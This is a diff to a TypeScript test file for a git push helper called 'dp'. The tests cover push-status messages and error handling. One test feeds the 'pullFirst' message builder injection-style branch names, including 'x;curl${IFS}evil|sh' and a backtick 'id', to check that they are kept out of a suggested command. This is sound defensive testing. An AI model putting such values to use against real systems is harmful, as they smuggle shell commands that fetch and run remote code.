@@ -8,6 +8,7 @@ import {
   chosenToken,
   failedText,
   isQuiet,
+  knownText,
   lineView,
   listText,
   LOOPBACK,
@@ -20,6 +21,7 @@ import {
   tokenChoice,
   tokenLabel,
 } from "../../ui/src/common/pushText.js";
+import { pullFirst } from "../../src/shared/pushWords.js";
 
 const ADDRESS = "https://git.example.org/team/shop.git";
 const state = (o: Partial<PushState> = {}): PushState => ({
@@ -78,13 +80,44 @@ describe("which projects get a line", () => {
 
   it("shows always with one project, and a repository of several once", () => {
     const shared = state({ repository: { name: "work", own: false, projects: ["shop", "bank"] } });
-    expect(showsPushLine("shop", shared, false)).toBe(true);
-    expect(showsPushLine("bank", shared, false)).toBe(false);
-    expect(showsPushLine("bank", shared, true)).toBe(true);
-    expect(showsPushLine("shop", state(none), false)).toBe(false);
-    expect(showsPushLine("shop", state(none), true)).toBe(true);
+    expect(showsPushLine("shop", shared, ["shop", "bank"])).toBe(true);
+    expect(showsPushLine("bank", shared, ["shop", "bank"])).toBe(false);
+    expect(showsPushLine("bank", shared, ["bank"])).toBe(true);
+    // The model of "shop" cannot be read, so it is not on the page: the repository still has its line.
+    expect(showsPushLine("bank", shared, ["bank", "till"])).toBe(true);
+    expect(showsPushLine("shop", state(none), ["shop", "bank"])).toBe(false);
+    expect(showsPushLine("shop", state(none), ["shop"])).toBe(true);
     expect(listText(["Shop", "Bank", "Cards"])).toBe("Shop, Bank and Cards");
     expect(listText(["Shop"])).toBe("Shop");
+  });
+});
+
+describe("what is known without asking", () => {
+  it("says only what dp knows", () => {
+    expect(knownText(state())).toBe("2 commits not pushed, as of the last push or pull.");
+    expect(knownText(state({ known: null }))).toBe("Nothing was pushed from here yet.");
+    expect(knownText(state({ known: { commits: 0, other: 0 } }))).toBe("Everything was pushed, as of the last push or pull.");
+    expect(knownText(state(none))).toBe("No remote is set, so dp does not push this history.");
+    // No branch, or a repository that dp cannot look at: nothing is said of what was pushed.
+    expect(knownText(state({ branch: null, known: null }))).toBe("This repository is on no branch, and dp pushes the branch it is on.");
+    expect(knownText(state({ ...none, hasRemote: null, known: null }))).toBe("dp cannot tell where this history is pushed.");
+  });
+
+  it("keeps the button while another git job runs: the dialog asks anew", () => {
+    const view = lineView(state({ refused: { code: "busy", reason: "dp is working in this repository." } }));
+    expect(view).toMatchObject({ push: true, refused: "dp is working in this repository." });
+  });
+});
+
+describe("an answer that did not come", () => {
+  it("may be done all the same; a refusal of dp is not", async () => {
+    // By a name that the type check does not follow: the page's own files import without endings.
+    const api = "../../ui/src/api.js";
+    const { ApiError, mayBeDone } = await import(api);
+    expect(mayBeDone(new TypeError("Failed to fetch"))).toBe(true);
+    expect(mayBeDone(new ApiError("Gateway time-out", 504))).toBe(true);
+    expect(mayBeDone(new ApiError("You need `push` here", 403))).toBe(false);
+    expect(mayBeDone(new ApiError("Something changed", 409, [], { code: "changed" }))).toBe(false);
   });
 });
 
@@ -102,6 +135,12 @@ describe("the words of the push", () => {
       `Pushed 1 commit to main at ${ADDRESS}, which did not have this branch before. The remote took the saved token "forge".`,
     );
     expect(pushedText({ ...push, commits: 0 })).toBe(`Pushed main to ${ADDRESS}. It had the commits already, on another branch.`);
+  });
+
+  it("puts a branch in a command only when it is no more than a name", () => {
+    expect(pullFirst("feature/a-1.x")).toBe("The remote has commits this project does not have. Pull first (git pull origin feature/a-1.x in the project folder), then push again.");
+    for (const odd of ["x;curl${IFS}evil|sh", "`id`", "-f", "a b"])
+      expect(pullFirst(odd)).toBe("The remote has commits this project does not have. Pull first (git pull, with this branch, in the project folder), then push again.");
   });
 
   it("does not say dp did not push where nobody knows, or where nothing failed", () => {
